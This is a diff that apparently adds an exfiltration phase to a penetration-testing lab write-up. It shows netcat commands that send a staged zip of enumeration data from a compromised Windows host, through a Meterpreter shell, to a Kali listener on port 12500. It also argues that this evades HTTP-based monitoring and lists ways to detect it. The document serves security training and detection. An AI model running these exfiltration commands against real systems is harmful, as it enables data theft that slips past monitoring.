@@ -107,3 +107,38 @@ powershell Compress-Archive -Path C:\Users\Public\enum_output.txt -DestinationPa
 ```
 <img width="613" height="276" alt="Screenshot 2026-10-02 112823" src="https://github.com/user-attachments/assets/4c97f1a1-2c04-4e9e-838b-f5b4f0622744" />
 
+
+## Phase 3: Non-Standard Data Exfiltration
+
+### Exfiltration Method
+Raw TCP socket transfer using netcat (nc.exe)
+
+### Technical Justification
+Raw TCP via netcat carries no application-layer protocol headers — there are no HTTP GET/POST requests, no URI patterns, no content-type fields, and no TLS handshake for a proxy to inspect. Standard network monitoring tools and perimeter firewalls that key on HTTP/HTTPS signatures or known protocol behavior will not flag a raw binary stream on port 12500. The traffic appears as an unclassified outbound TCP connection, which blends into normal background noise on networks without full packet capture or behavioral baselines.
+
+### Detection Risk
+An organization could detect this method by monitoring for outbound connections on non-standard ports, alerting on large data transfers to external IPs that have no prior communication history, or deploying a full packet capture solution that flags unclassified protocol traffic. Netcat specifically has known signatures in some IDS rulesets.
+
+### Commands Used
+
+Kali listener:
+```bash
+nc -lvnp 12500 > /tmp/received_staged.zip
+```
+
+Windows transfer via Meterpreter shell:
+```cmd
+C:\Users\Public\nc.exe 10.0.17.43 12500 < C:\Users\Public\staged.zip
+```
+
+Extraction and verification on Kali:
+```bash
+unzip /tmp/received_staged.zip -d /tmp/extracted/
+cat /tmp/extracted/enum_output.txt
+```
+<img width="1305" height="785" alt="Screenshot 2026-10-02 114239" src="https://github.com/user-attachments/assets/1d0c86fd-222f-4ce8-a236-edbb77ce0f2f" />
+
+<img width="644" height="161" alt="Screenshot 2026-10-02 114337" src="https://github.com/user-attachments/assets/cef3425b-9df9-4184-b995-cafae60a8f6c" />
+<img width="639" height="636" alt="Screenshot 2026-10-02 114341" src="https://github.com/user-attachments/assets/271384f0-6d7b-45e9-889f-c049d1cc84c4" />
+
+
